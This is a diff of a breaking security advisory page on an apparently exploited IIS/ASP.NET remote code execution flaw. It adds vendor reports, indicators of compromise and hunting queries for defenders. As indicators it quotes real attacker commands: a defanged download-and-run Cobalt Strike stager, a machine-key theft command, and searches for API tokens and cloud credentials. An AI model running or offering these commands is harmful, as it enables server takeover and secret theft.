@@ -4,21 +4,21 @@
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
 <title>Breaking: NemesIIS, a one-request takeover of IIS servers, is being exploited · zevaryx</title>
-<meta name="description" content="Breaking: NemesIIS (CVE-2026-142748) lets anyone take over a Windows web server running ASP.NET with one request, and attackers are using it. The patches by Windows version, stopgaps, indicators of compromise, and hunting queries for Defender, Sentinel, Splunk, Elastic and Sigma.">
+<meta name="description" content="Breaking: NemesIIS (CVE-2026-142748) lets anyone take over a Windows web server running ASP.NET with one request, and attackers are using it. The patches by Windows version, stopgaps, indicators of compromise, and hunting queries for Defender, Sentinel, Splunk, Elastic, Sigma and Suricata.">
 <meta name="theme-color" content="#07060f">
 <link rel="canonical" href="https://zevaryx.github.io/cybersec-hub/news/breaking/nemesiis/">
 <link rel="alternate" type="application/rss+xml" title="zevaryx · cybersec hub" href="https://zevaryx.github.io/cybersec-hub/feed.xml">
 <meta property="og:type" content="article">
 <meta property="og:site_name" content="zevaryx · cybersec hub">
 <meta property="og:title" content="Breaking: NemesIIS, a one-request takeover of IIS servers, is being exploited">
-<meta property="og:description" content="Patch the .NET Framework, not just Windows, and restart. The updates by version, stopgaps, indicators of compromise, and hunting queries for Defender, Sentinel, Splunk, Elastic and Sigma.">
+<meta property="og:description" content="Patch the .NET Framework, not just Windows, and restart. The updates by version, stopgaps, indicators of compromise, and hunting queries for Defender, Sentinel, Splunk, Elastic, Sigma and Suricata.">
 <meta property="og:url" content="https://zevaryx.github.io/cybersec-hub/news/breaking/nemesiis/">
 <meta property="og:image" content="https://zevaryx.github.io/cybersec-hub/news/breaking/nemesiis/og-image.png">
 <meta property="og:image:width" content="1200">
 <meta property="og:image:height" content="630">
 <meta property="og:image:alt" content="A red BREAKING banner over the headline: NemesIIS, a one-request takeover of IIS servers, is being exploited.">
 <meta property="article:published_time" content="2026-12-09T12:46:00-07:00">
-<meta property="article:modified_time" content="2026-12-09T12:46:00-07:00">
+<meta property="article:modified_time" content="2026-12-09T13:50:00-07:00">
 <meta name="twitter:card" content="summary_large_image">
 <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' fill='%2307060f'/%3E%3Cpath d='M16 4 29 27H3z' fill='none' stroke='%23ff3b5c' stroke-width='2.5'/%3E%3Cpath d='M16 12v8M16 23v1' stroke='%23ff3b5c' stroke-width='2.5'/%3E%3C/svg%3E">
 <link rel="preload" href="../../../shared/fonts/chakra-petch-latin-700.woff2" as="font" type="font/woff2" crossorigin>
@@ -34,9 +34,9 @@
     <h1 class="article-title">NemesIIS: Windows web servers running ASP.NET are being taken over with one request</h1>
     <div class="status-banner" data-status="BREAKING">
       <span class="bn-chip" data-status="BREAKING">BREAKING</span>
-      <p>This story is breaking. <span class="bn-detail">Last updated <time datetime="2026-12-09T12:46:00-07:00">9 Dec 2026, 12:46 MST</time> · first published <time datetime="2026-12-09T12:46:00-07:00">9 Dec 2026, 12:46 MST</time> · <a href="#updates">update log</a></span></p>
+      <p>This story is breaking. <span class="bn-detail">Last updated <time datetime="2026-12-09T13:50:00-07:00">9 Dec 2026, 13:50 MST</time> · first published <time datetime="2026-12-09T12:46:00-07:00">9 Dec 2026, 12:46 MST</time> · <a href="#updates">update log</a></span></p>
     </div>
-    <p class="lede">A flaw in classic ASP.NET, the web framework built into Windows, lets anyone on the internet run code on a server with a single web request: no password, no click, and no special setup, because a fresh install with the default website is enough. Microsoft fixed it on Tuesday, 8 December. By Wednesday morning attackers were using it, and one security company alone had counted more than 500 servers hit. If you run IIS, including Exchange, WSUS, Remote Desktop Web Access or your own .NET sites, <b>install the December .NET Framework update and restart today</b>. The Windows update on its own doesn't fix it. Then check whether you were hit: this page has the patches, the signs to look for, and queries for the tools you already have.</p>
+    <p class="lede">A flaw in classic ASP.NET, the web framework built into Windows, lets anyone on the internet run code on a server with a single web request: no password, no click, and no special setup, because a fresh install with the default website is enough. Microsoft fixed it on Tuesday, 8 December. By Wednesday morning attackers were using it, and one security company alone had counted more than 500 servers hit; by the afternoon, attackers were trying to deploy ransomware. If you run IIS, including Exchange, WSUS, Remote Desktop Web Access or your own .NET sites, <b>install the December .NET Framework update and restart today</b>. The Windows update on its own doesn't fix it. Then check whether you were hit: this page has the patches, the signs to look for, and queries for the tools you already have.</p>
   </div>
 </header>
 
@@ -50,7 +50,7 @@
       <li><a href="#stopgap">If you can't patch today</a></li>
       <li><a href="#seen">What attackers are doing</a></li>
       <li><a href="#iocs">Indicators of compromise</a></li>
-      <li><a href="#hunt">Hunting queries: Defender, Sentinel, Splunk, Elastic, Sigma</a></li>
+      <li><a href="#hunt">Hunting queries: Defender, Sentinel, Splunk, Elastic, Sigma, Suricata, osquery</a></li>
       <li><a href="#scripts">PowerShell: check a server</a></li>
       <li><a href="#check">Check a log line or command line</a></li>
       <li><a href="#compromised">If you find signs of compromise</a></li>
@@ -68,13 +68,14 @@
       <h2>The short version</h2>
       <ul class="rules">
         <li><b>What:</b> NemesIIS (CVE-2026-142748) is a pre-authentication remote code execution flaw in classic ASP.NET on the .NET Framework, served by IIS. Microsoft rates it Critical, CVSS 9.8. One crafted request runs the attacker's code as the website's application pool account, which is SYSTEM on Exchange.</li>
-        <li><b>Being exploited now.</b> CISA added it to its Known Exploited Vulnerabilities catalog on 9 December and gave federal agencies until <b>12 December</b>. Huntress counts "over 532 servers in about 465 organizations"; Field Effect, watchTowr and VulnCheck report attacks too, and GreyNoise and Blackpoint have, according to BleepingComputer. A proof of concept and a full technical write-up are public.</li>
+        <li><b>Being exploited now.</b> CISA added it to its Known Exploited Vulnerabilities catalog on 9 December and gave federal agencies until <b>12 December</b>. Huntress counts "over 532 servers in about 465 organizations"; Field Effect, watchTowr and VulnCheck report attacks too, and GreyNoise and Blackpoint have, according to BleepingComputer. The UK's NCSC and Canada's Cyber Centre have issued alerts. A proof of concept and a full technical write-up are public.</li>
+        <li><b>It has moved past testing.</b> Bitdefender has seen "multiple attempted ransomware deployments" (Mallox, running as SYSTEM) and cryptomining. Rapid7 has seen Cobalt Strike installed, and attackers <b>copying the server's ASP.NET machine key</b> "to establish persistence after a patch".</li>
         <li><b>The fix is the .NET Framework update, plus a restart.</b> It's a separate update from Windows' monthly cumulative update. Field Effect warns that servers that got only the Windows update "remain vulnerable". Until the server restarts, the old code stays loaded. <a href="#patch">The updates, by version.</a></li>
         <li><b>Windows Server 2012 and 2012 R2: no fix listed.</b> Microsoft's table has none, the researchers say 2012 is vulnerable, and Field Effect has seen 2012 R2 servers exploited. Take them off the internet.</li>
         <li><b>ASP.NET Core and .NET 5 or later are not affected.</b> Only classic ASP.NET on the .NET Framework.</li>
         <li><b>Can't patch today?</b> Put a web application firewall rule in front (Microsoft, Akamai and others have published them), take admin portals off the internet, and turn off legacy path handling where your apps allow it. These buy time; none is a fix.</li>
-        <li><b>Then hunt.</b> On the server: w3wp.exe starting cmd.exe, PowerShell, whoami or vbc.exe, and files named <code>C:\Windows\TEMP\o_??????.txt</code>. In IIS logs: paths with <code>Shared+Sub+New</code>, <code>/.../</code> segments and <code>WinSxS</code>. <a href="#iocs">Indicators</a>, <a href="#hunt">queries</a> and <a href="#scripts">scripts</a> below.</li>
-        <li><b>Found it?</b> Patching doesn't evict anyone. Isolate the server, keep the evidence, rotate every secret the site could read (connection strings, cloud keys, machine keys), and consider a rebuild. Attackers have been seen searching web folders for exactly those secrets, and we've seen them go after AI and cloud API keys too.</li>
+        <li><b>Then hunt.</b> On the server: w3wp.exe starting cmd.exe, PowerShell, whoami or vbc.exe, files named <code>C:\Windows\TEMP\o_??????.txt</code> or <code>C:\Windows\System32\svchost.?????.exe</code>, and connections to <code>38.33.137.0/24</code>. In IIS logs: paths with <code>Shared+Sub+New</code>, <code>/.../</code> segments and <code>WinSxS</code>. <a href="#iocs">Indicators</a>, <a href="#hunt">queries</a> and <a href="#scripts">scripts</a> below.</li>
+        <li><b>Found it?</b> Patching doesn't evict anyone. Isolate the server, keep the evidence, rotate every secret the site could read (connection strings, cloud keys), regenerate the machine key, because attackers have been seen stealing it, and consider a rebuild. Attackers have been seen searching web folders for exactly those secrets, and we've seen them go after AI and cloud API keys too.</li>
         <li><b>Also patch iis2bleed</b> (CVE-2026-145705), an HTTP.sys bug fixed in the Windows cumulative update that researchers say can leak the ASP.NET machine key. Different update; install both.</li>
       </ul>
     </div>
@@ -158,7 +159,7 @@
   <section id="seen" class="article-sec" aria-labelledby="seen-h">
     <h2 id="seen-h">What attackers are doing</h2>
     <aside class="callout" data-kind="verified">
-      <p class="callout-label">Verified: we read Huntress's and Field Effect's reports in full</p>
+      <p class="callout-label">Verified: we read Huntress's, Field Effect's, Bitdefender's and Rapid7's reports in full</p>
       <p>Their observations come from their own customers' servers. Other companies' numbers below come from news reports and are labelled.</p>
     </aside>
     <h3>Huntress: about 400 servers, then more than 500</h3>
@@ -173,6 +174,20 @@
     <p>Two details matter for hunting. Each request that reaches the compiler makes the IIS worker start <code>vbc.exe</code> twice: "182 processes for 91 compile events". And "HTTP status codes don't reliably tell whether an exploit worked": in one log, 66 of 128 exploit requests returned 500 and 47 returned 200.</p>
     <h3>Field Effect: a dozen organizations in three hours, then a payload</h3>
     <p>Field Effect saw command execution through IIS worker processes "at more than a dozen unrelated organizations within a window of less than three hours" on 9 December, on servers "from Windows Server 2012 R2 to Windows Server 2022". It describes four variants: <code>cmd /c whoami&amp;echo RCE:&amp;set /a &lt;random number&gt;-1</code>; <code>cmd.exe /c echo HG&lt;eight hex characters&gt; &amp;&amp; whoami</code>; an encoded PowerShell script that writes and deletes <code>zz_probe.txt</code> in each web folder to find where a web shell could go; and PowerShell started directly by w3wp.exe that downloads and runs <code>hxxp://149.104.111[.]71/x</code> in memory. "The campaign has moved past validation." It saw no web shells or persistence yet, but warns that "in-memory execution of an unknown payload means their absence on disk should not be read as reassurance".</p>
+    <h3 id="bitdefender">Bitdefender: ransomware attempts and Cobalt Strike</h3>
+    <p>Bitdefender saw exploitation "starting at 08:44 UTC" on 9 December: scans and test commands first, then "within hours" one large automated campaign. Its telemetry shows "multiple attempted ransomware deployments" of Mallox, which "ran as SYSTEM", and cryptojacking. The chain it describes:</p>
+    <ul class="rules">
+      <li>The IIS worker starts <code>vbc.exe</code>, then PowerShell, sometimes <code>sqlps.exe</code>, the SQL Server PowerShell host, with <code>-NoProf -NonInterac -OutPutFormat Text -Encod…</code>.</li>
+      <li>That downloads a script from <code>38.33.137[.]165</code> (the <code>/Wmdrb</code> path, on ports that change) which turns off AMSI, Windows' script scanning, and loads a Cobalt Strike beacon into memory. Nothing executable is written to disk.</li>
+      <li>The beacon talks to port 21053 under <code>/Swagger/</code> paths, from inside <code>werfault.exe</code> or <code>svchost.exe -k wksvc</code>.</li>
+      <li>A named pipe ending <code>\pipe\spoolss</code> behind 32 hex characters, a print-spooler trick, takes it from the application pool account to SYSTEM.</li>
+      <li>The ransomware lands as <code>C:\Windows\System32\svchost.</code> plus five random characters, <code>.exe</code>. "The real service host has no such name."</li>
+    </ul>
+    <p>It also saw a dropper disguised as a picture, saved as <code>C:\Users\Public\nvm.exe</code>, and a self-deleting <code>C:\ProgramData\b.bat</code>. One detail suggests an existing criminal operation that added NemesIIS to its kit: "The toolkit is older than this vulnerability. The same loader was seen on SQL Servers without IIS from late November". So a <code>sqlps.exe</code> hit that doesn't involve the IIS worker may be something else, and still worth chasing. Bitdefender publishes <a href="https://github.com/bitdefender/malware-ioc/blob/master/2026_12-nemesiis-iocs.csv">its full indicator list</a> and osquery queries for its own customers' Live Search.</p>
+    <h3 id="rapid7">Rapid7: stealing the machine key to get back in after a patch</h3>
+    <p>Rapid7 saw the same Cobalt Strike stager, <code>IEX ((new-object net.webclient).downloadstring('hxxp://38.33.137[.]165:30858/Wmdrb'))</code>, and published the beacon's settings: version 4.4, port 21053, and a user agent from Firefox 3.6 on Windows XP. More important for everyone who has already patched: "Rapid7 observed the threat actors target machine keys on the impacted servers to establish persistence after a patch." The command searched .NET's config files for <code>machineKey</code> and dumped the registry key where ASP.NET keeps the keys it generates itself:</p>
+    <pre class="code"><code>cmd.exe /c (echo NEMESIIStzfn900&amp;findstr /s /i /c:machineKey C:\WINDOWS\Microsoft.NET\Framework64\v4.0.30319\Config\*.config&amp;echo NEMESIIStzfn901&amp;findstr /s /i /c:machineKey C:\WINDOWS\Microsoft.NET\Framework\v4.0.30319\Config\*.config&amp;echo NEMESIIStzfn902&amp;whoami /user&amp;echo NEMESIIStzfn903&amp;reg query HKLM\SOFTWARE\Microsoft\ASP.NET\4.0.30319.0\AutoGenKeys /s) &gt; C:\WINDOWS\TEMP\o_yvsho6.txt 2&gt;&amp;1</code></pre>
+    <p>The output file held "the full AutoGenKeyV4 Machine key". With the machine key, an attacker can forge ViewState, and that runs code on the server whether or not NemesIIS is patched. If a server was exploited, <a href="#compromised">regenerate its machine key</a>, including the auto-generated one. Rapid7 also lists 16 source addresses it saw attacking; we haven't copied them, because scanning addresses change constantly, but they're <a href="https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/#indicators-of-compromise">in Rapid7's post</a>.</p>
     <h3 id="firsthand">Seen first-hand: going after API keys</h3>
     <aside class="callout" data-kind="verified">
       <p class="callout-label">First-hand: seen by the author on affected servers</p>
@@ -187,24 +202,34 @@
     <p>Huntress saw a similar search for connection strings, AWS keys and machine keys. Together they say the same thing: attackers want the keys that reach beyond the server, so rotate them. <a href="NemesIIS_LeakScope.ps1" download>NemesIIS_LeakScope.ps1</a> repeats all of these searches on a server and lists what it finds, without showing the values.</p>
     <h3>Others</h3>
     <ul class="rules">
-      <li><span class="kind" data-kind="verified">read</span> <b>CISA</b> added CVE-2026-142748 to the KEV catalog on 9 December, due 12 December, with forensic triage required. Microsoft's own advisory still marked it as not exploited in its 9 December revision.</li>
+      <li><span class="kind" data-kind="verified">read</span> <b>CISA</b> added CVE-2026-142748 to the KEV catalog on 9 December, due 12 December, with forensic triage required. Microsoft's own advisory still marks it as not exploited (revision 2, 9 December, checked in Microsoft's update API).</li>
+      <li><span class="kind" data-kind="verified">read</span> The <b>UK's NCSC</b> is "aware of active exploitation" and suggests isolating affected systems and replacing them "with a new, fully up-to-date system". <b>Canada's Cyber Centre</b> (AL26-030) adds "Rotate ASP.NET machine keys and restart the service." NHS England (CC-4911) and Turkey's national CERT (TR-26-1727) have also issued alerts; we couldn't open them.</li>
       <li><span class="kind" data-kind="verified">read</span> <b>VulnCheck</b>'s canaries "began detecting exploitation" shortly after 9 a.m. Eastern on 9 December. <b>watchTowr</b>'s honeypots captured in-the-wild exploitation the same day.</li>
       <li><span class="kind" data-kind="reported">reported</span> <b>GreyNoise</b> recorded nearly 220 events, the earliest at 23:24 UTC on 8 December, mostly from IP addresses in France, BleepingComputer reports; Searchlight cites the same time. <b>Previdian</b> counted "a little more than 1,900 attempts from 50 unique attacker IP addresses", and <b>Blackpoint</b> saw a Windows variant of the TDGate remote access trojan delivered, both via BleepingComputer.</li>
       <li><span class="kind" data-kind="verified">read</span> Many attempts fail. Kevin Beaumont: "most of the spray and pray people doing NemesIIS don’t yet understand that x86 folder paths don’t work on AMD64 so their payloads don’t work". He adds that it's "easy to do" right. Don't count on attackers staying confused.</li>
     </ul>
-    <p>Nobody has attributed the activity to a named group. Huntress: "We do not attribute the activity to a named actor." Field Effect says the activity may involve more than one actor.</p>
+    <p>Nobody has attributed the activity to a named group. Huntress: "We do not attribute the activity to a named actor." Field Effect says the activity may involve more than one actor. Bitdefender separates one large automated campaign from "two smaller, separate patterns" that "use different servers".</p>
   </section>
 
   <section id="iocs" class="article-sec" aria-labelledby="iocs-h">
     <h2 id="iocs-h">Indicators of compromise</h2>
-    <p>From Huntress's and Field Effect's reports, and what we've seen first-hand. Random values change on every host, so match the fixed parts. Both companies left out attacker IP addresses because the list changes constantly; we have done the same, apart from the one payload server Field Effect names.</p>
+    <p>From Huntress's, Field Effect's, Bitdefender's and Rapid7's reports, CERT-EU's advisory, and what we've seen first-hand. Random values change on every host, so match the fixed parts. We leave out the addresses attacks come <em>from</em>, because they change constantly (Rapid7 lists 16 <a href="https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/#indicators-of-compromise">in its post</a>), and list only the servers that payloads come from or report to. Bitdefender's <a href="https://github.com/bitdefender/malware-ioc/blob/master/2026_12-nemesiis-iocs.csv">full list</a> has every port and path it saw.</p>
     <div class="table-wrap">
       <table class="pred-table ioc-table">
         <thead><tr><th scope="col">Where</th><th scope="col">Indicator</th><th scope="col">What it is</th><th scope="col">Source</th></tr></thead>
         <tbody>
           <tr><td>Network</td><td><code>kaquanhao.oss-cn-hongkong[.]aliyuncs[.]com</code></td><td>Download host for NukeRAT</td><td>Huntress</td></tr>
           <tr><td>Network</td><td><code>149.104.111[.]71</code>, <code>hxxp://149.104.111[.]71/x</code></td><td>PowerShell payload run in memory</td><td>Field Effect</td></tr>
-          <tr><td>Process</td><td>w3wp.exe → cmd.exe, powershell.exe, whoami.exe, HOSTNAME.EXE</td><td>Code running inside the IIS worker</td><td>both</td></tr>
+          <tr><td>Network</td><td><code>38.33.137[.]165</code> port 21053; the range <code>38.33.137[.]0/24</code></td><td>Cobalt Strike server; Bitdefender says to treat the whole range as hostile, since the attackers rotate addresses and ports in it</td><td>Bitdefender, Rapid7</td></tr>
+          <tr><td>Network</td><td><code>hxxp://38.33.137[.]165:30858/Wmdrb</code>, and <code>/Wmdrb</code> on other ports and on <code>.163</code> and <code>.145</code>. SHA-256 <code>49802358d111c1e28a9919f50cc3e42f146381ec27bf3135c32035866ff3f377</code></td><td>Stager script, run in memory. It never lands on disk, so the hash only helps a proxy, sandbox or network sensor that hashes downloads</td><td>Bitdefender, Rapid7</td></tr>
+          <tr><td>Network</td><td>GET <code>/Swagger/Display/ver2/v9.26/cloud/2A8GE</code>, POST <code>/Swagger/Define/ver2/v4.01/cloud/XLNZ7</code></td><td>Cobalt Strike beacon traffic</td><td>Bitdefender, Rapid7</td></tr>
+          <tr><td>Network</td><td><code>38.33.129[.]162</code> (ports 14571, 49052) and <code>38.33.135[.]99</code> (ports 17296, 31638), with <code>/Swagger/</code> beacon paths</td><td>The same loader on SQL Servers without IIS, from 30 November; may predate NemesIIS on your network</td><td>Bitdefender</td></tr>
+          <tr><td>Network</td><td>User agent <code>Mozilla/5.0 (Windows; U; Windows NT 5.1; fr; rv:1.9.2) Gecko/20100115 Firefox/3.6</code></td><td>The beacon's browser string</td><td>Rapid7</td></tr>
+          <tr><td>Network</td><td>Outbound TCP port 4999 from PowerShell</td><td>Campaign traffic</td><td>Bitdefender</td></tr>
+          <tr><td>Network</td><td><code>hxxp://212.83.162[.]37/band.png</code></td><td>An executable disguised as a PNG</td><td>Bitdefender</td></tr>
+          <tr><td>Process</td><td>w3wp.exe → cmd.exe, powershell.exe, sqlps.exe, whoami.exe, HOSTNAME.EXE</td><td>Code running inside the IIS worker</td><td>Huntress, Field Effect, Bitdefender</td></tr>
+          <tr><td>Process</td><td><code>werfault.exe</code> with no crash, making web connections; <code>svchost.exe -k wksvc</code> with an unexpected parent</td><td>Where the Cobalt Strike beacon runs</td><td>Bitdefender, Rapid7</td></tr>
+          <tr><td>Named pipe</td><td><code>\pipe\spoolss</code> preceded by 32 hex characters</td><td>Print-spooler escalation to SYSTEM</td><td>Bitdefender</td></tr>
           <tr><td>Process</td><td>w3wp.exe → vbc.exe, in pairs</td><td>A page compiled as VB.NET: two per exploit request</td><td>Huntress</td></tr>
           <tr><td>Command</td><td><code>"C:\Windows\System32\cmd.exe" /c [command] &gt; C:\Windows\TEMP\o_[6 characters].txt 2&gt;&amp;1</code></td><td>Run-and-read-back loader</td><td>Huntress</td></tr>
           <tr><td>Command</td><td><code>cmd /c echo NEMESIIS-RCE:[token] ... &amp; whoami</code></td><td>One-request check</td><td>Huntress</td></tr>
@@ -212,23 +237,31 @@
           <tr><td>Command</td><td><code>echo HG[8 hex characters] &amp;&amp; whoami</code></td><td>Random-marker check</td><td>Field Effect</td></tr>
           <tr><td>Command</td><td><code>powershell -NoP -NonI -Exec Bypass -EncodedCommand</code> from w3wp.exe</td><td>Writable-folder probe</td><td>Field Effect</td></tr>
           <tr><td>Command</td><td><code>iex(irm('http:{0}{0}149.104.111[.]71{0}x'-f[char]47))</code></td><td>Download and run, slashes hidden</td><td>Field Effect</td></tr>
+          <tr><td>Command</td><td><code>-NoProf -NonInterac -OutPutFormat Text -Encod…</code>, encoded text starting <code>PAAjACAAVgBhAGwAaQBkAGEAdABlACAAYwBsAHUAcwB0AGUAcgAg</code></td><td>Cobalt Strike stager</td><td>Bitdefender</td></tr>
+          <tr><td>Command</td><td><code>(IEX ((new-object net.webclient).downloadstring('…/Wmdrb'))</code></td><td>Cobalt Strike stager</td><td>Rapid7</td></tr>
+          <tr><td>Command</td><td><code>findstr /s /i /c:machineKey …\Config\*.config</code> and <code>reg query HKLM\SOFTWARE\Microsoft\ASP.NET\4.0.30319.0\AutoGenKeys /s</code>, between <code>echo NEMESIIS…</code> markers</td><td>Stealing the machine key</td><td>Rapid7</td></tr>
           <tr><td>Command</td><td><code>findstr /si /i /m "connectionString AWS_ACCESS_KEY_ID …" C:\inetpub\wwwroot\*</code></td><td>Search for secrets</td><td>Huntress</td></tr>
           <tr><td>Command</td><td><code>findstr /m</code> over <code>C:\inetpub</code> <code>*.config</code> and <code>*.json</code> for <code>AKIA</code>, <code>sk-ant-</code>, <code>sk-proj-</code>, <code>AIza</code>, <code>hf_</code>, <code>ghp_</code>, <code>xoxb-</code></td><td>Search for API tokens</td><td>Seen first-hand</td></tr>
           <tr><td>Command</td><td>Environment variables printed from the IIS worker</td><td>Collecting keys set for the machine or app pool</td><td>Seen first-hand</td></tr>
           <tr><td>File access</td><td><code>C:\Users\*\.aws\credentials</code></td><td>AWS credential files</td><td>Seen first-hand</td></tr>
           <tr><td>File</td><td><code>C:\Windows\TEMP\o_[a-z0-9]{6}.txt</code></td><td>Loader output; copy it before cleaning up</td><td>Huntress</td></tr>
           <tr><td>File</td><td><code>C:\Windows\Temp\gp.exe</code></td><td>GodPotato, fetched with certutil.exe</td><td>Huntress</td></tr>
+          <tr><td>File</td><td><code>C:\Windows\System32\svchost.[5 random characters].exe</code>, for example <code>svchost.7LMre.exe</code>. SHA-256 <code>0c1abd84493b0f6b8599c643fdfa448c3f48b50035f2df16e09f4d1f803e39b7</code></td><td>Mallox ransomware, run as SYSTEM</td><td>Bitdefender</td></tr>
+          <tr><td>File</td><td><code>C:\Users\Public\nvm.exe</code>. SHA-256 <code>56813d5b3e613d332cb471b1a777c111a87cb16bfa568a23b639f7bc16b17666</code></td><td>Dropper from <code>band.png</code></td><td>Bitdefender</td></tr>
+          <tr><td>File</td><td><code>C:\ProgramData\b.bat</code> (run, then deleted)</td><td>Batch file fetched by PowerShell</td><td>Bitdefender</td></tr>
           <tr><td>File</td><td><code>zz_probe.txt</code> in web folders (written and deleted); output lines starting <code>W|</code> or <code>D|</code></td><td>Writable-folder probe</td><td>Field Effect</td></tr>
           <tr><td>IIS log</td><td>Path starting <code>/:”,1)</code> (a right curly quote, U+201D). Regex: <code>^/:”,1\)</code></td><td>Start of every exploit request Huntress analyzed</td><td>Huntress</td></tr>
           <tr><td>IIS log</td><td><code>Shared+Sub+New … HttpContext.Current.Response</code>. Regex: <code>Shared[+\s]Sub[+\s]New.*HttpContext\.Current\.Response</code></td><td>The injected VB code (IIS logs spaces as +)</td><td>Huntress</td></tr>
           <tr><td>IIS log</td><td><code>Sub+R(__ctrl) #Const+P=1 #EndIf</code></td><td>The payload's wrapper</td><td>Huntress</td></tr>
           <tr><td>IIS log</td><td><code>/.../</code> seven or eight times, then <code>Windows/WinSxS/…aspnet_webadmin_b03f5f7f11d50a3a…/default.aspx</code>. Regex: <code>(/\.\.\.){7,8}/Windows/WinSxS/[^/]*aspnet_webadmin_b03f5f7f11d50a3a[^/]*/default\.aspx</code></td><td>The route to a built-in page that compiles as VB</td><td>Huntress</td></tr>
           <tr><td>IIS log</td><td>GETs for <code>o_[6 characters].txt</code>; exploit requests with no User-Agent; padding-only paths of 250 to 298 characters; bursts of the same payload with different WinSxS folder names, 404 then 200</td><td>Read-back, scanning and guessing</td><td>Huntress</td></tr>
+          <tr><td>IIS log</td><td>Encoded full-width quote <code>%EF%BC%82</code>, paragraph separator <code>%E2%80%A9</code>, and a cookieless token such as <code>/(X(A))/</code></td><td>Other shapes of the same request</td><td>Bitdefender, CERT-EU</td></tr>
+          <tr><td>IIS log</td><td>404 for an 8.3 short name such as <code>WEB~1.CON</code>, then 206 responses to the same client</td><td>A possible <a href="#iis2bleed">iis2bleed</a> attempt. Short-name 404s alone are common from scanners</td><td>CERT-EU</td></tr>
           <tr><td>Response</td><td><code>X-Marker: hackedhacked</code></td><td>The header Searchlight's public proof of concept sets; Huntress saw "its harmless response header" in one incident</td><td>Searchlight, Huntress</td></tr>
         </tbody>
       </table>
     </div>
-    <p class="muted-note">Field Effect's MITRE ATT&amp;CK mapping: T1190 (Exploit Public-Facing Application), T1059.003 (Windows Command Shell), T1059.001 (PowerShell), T1027.010 (Command Obfuscation), T1070.004 (File Deletion).</p>
+    <p class="muted-note">Field Effect's MITRE ATT&amp;CK mapping: T1190 (Exploit Public-Facing Application), T1059.003 (Windows Command Shell), T1059.001 (PowerShell), T1027.010 (Command Obfuscation), T1070.004 (File Deletion). Bitdefender's hashes are of samples it says it hasn't analysed yet.</p>
     <p><b>Check HTTPERR too.</b> HTTP.sys rejects many malformed requests before IIS sees them, so they appear only in <code>C:\Windows\System32\LogFiles\HTTPERR</code>, not in the IIS logs. OffSeq says that in its tests, "12 of 19 attempts appeared only in HTTPERR".</p>
   </section>
 
@@ -236,18 +269,21 @@
     <h2 id="hunt-h">Hunting queries</h2>
     <aside class="callout" data-kind="speculation">
       <p class="callout-label">Ours: written from the published indicators, not tested on live data</p>
-      <p>We wrote these from Huntress's and Field Effect's indicators, checked the field names against each product's documented schema, ran the KQL through Microsoft's own Kusto parser (no syntax errors), and tested the regular expressions against the public exploit request. We haven't run them on a live tenant, because we don't have one with this attack in it. Expect to tune them: some web apps start processes by design, so baseline your servers before you alert. Start the time window on 8 December or earlier. A match on a request means an attempt, not a success; a match on a process means code ran.</p>
+      <p>We wrote these from Huntress's, Field Effect's, Bitdefender's and Rapid7's indicators, checked the field names against each product's documented schema, ran the KQL through Microsoft's own Kusto parser (no syntax errors), and tested the regular expressions against the public exploit request. We haven't run them on a live tenant, because we don't have one with this attack in it. The Sigma rules follow the published schema, and the Suricata rules follow Suricata 7's documented syntax, but we haven't run them through sigma-cli or Suricata. Expect to tune them: some web apps start processes by design, so baseline your servers before you alert. Start the time window on 8 December or earlier. A match on a request means an attempt, not a success; a match on a process means code ran.</p>
     </aside>
 
     <h3 id="hunt-mde">Microsoft Defender XDR (Advanced Hunting, KQL)</h3>
-    <p>Shells, PowerShell and discovery tools started by the IIS worker, labelled with the variant they match:</p>
+    <p>Kevin Beaumont publishes <a href="https://github.com/GossiTheDog/ThreatHunting/blob/master/AdvancedHuntingQueries/NemesIIS.ahq">broader IIS queries</a> that don't depend on any one campaign's indicators: new DLLs the worker loads, web shells written under <code>\inetpub\</code>, and the worker connecting to the internet. Run those too. Ours match the published behaviour. Shells, PowerShell and discovery tools started by the IIS worker, labelled with the variant they match:</p>
     <pre class="code"><code>DeviceProcessEvents
 | where Timestamp &gt; datetime(2026-12-08)
 | where InitiatingProcessFileName =~ "w3wp.exe"
     or (InitiatingProcessParentFileName =~ "w3wp.exe" and InitiatingProcessFileName in~ ("cmd.exe", "powershell.exe"))
 | where FileName in~ ("cmd.exe", "powershell.exe", "pwsh.exe", "whoami.exe", "hostname.exe", "ipconfig.exe",
-    "tasklist.exe", "netstat.exe", "net.exe", "net1.exe", "route.exe", "certutil.exe", "findstr.exe", "systeminfo.exe")
+    "tasklist.exe", "netstat.exe", "net.exe", "net1.exe", "route.exe", "certutil.exe", "findstr.exe", "systeminfo.exe",
+    "sqlps.exe", "reg.exe")
 | extend Match = case(
+    ProcessCommandLine has "AutoGenKeys" or ProcessCommandLine contains "/c:machineKey", "Rapid7: machine key theft",
+    ProcessCommandLine contains "Wmdrb" or ProcessCommandLine contains "-OutPutFormat Text -Encod", "Bitdefender, Rapid7: Cobalt Strike stager",
     ProcessCommandLine contains "NEMESIIS-RCE", "Huntress: one-request check",
     ProcessCommandLine matches regex @"(?i)\\TEMP\\o_[a-z0-9]{6}\.txt", "Huntress: run-and-read-back loader",
     ProcessCommandLine matches regex @"set /a \d{8}-1", "Huntress, Field Effect: arithmetic check",
@@ -261,29 +297,56 @@
 | project Timestamp, DeviceName, AccountName, FileName, ProcessCommandLine,
     InitiatingProcessFileName, InitiatingProcessCommandLine, Match
 | order by Timestamp asc</code></pre>
+    <p>The Cobalt Strike stager, whatever started it. Bitdefender saw the same loader on SQL Servers without IIS from late November, so this query doesn't require the IIS worker and starts on 25 November. <code>ViaIIS</code> tells you which kind of hit it is:</p>
+    <pre class="code"><code>DeviceProcessEvents
+| where Timestamp &gt; datetime(2026-11-25)
+| where ProcessCommandLine contains "Wmdrb"
+    or ProcessCommandLine contains "-OutPutFormat Text -Encod"
+    or ProcessCommandLine contains "PAAjACAAVgBhAGwAaQBkAGEAdABlACAAYwBsAHUAcwB0AGUAcgAg"
+| extend ViaIIS = InitiatingProcessFileName =~ "w3wp.exe" or InitiatingProcessParentFileName =~ "w3wp.exe"
+| project Timestamp, DeviceName, AccountName, FileName, ProcessCommandLine,
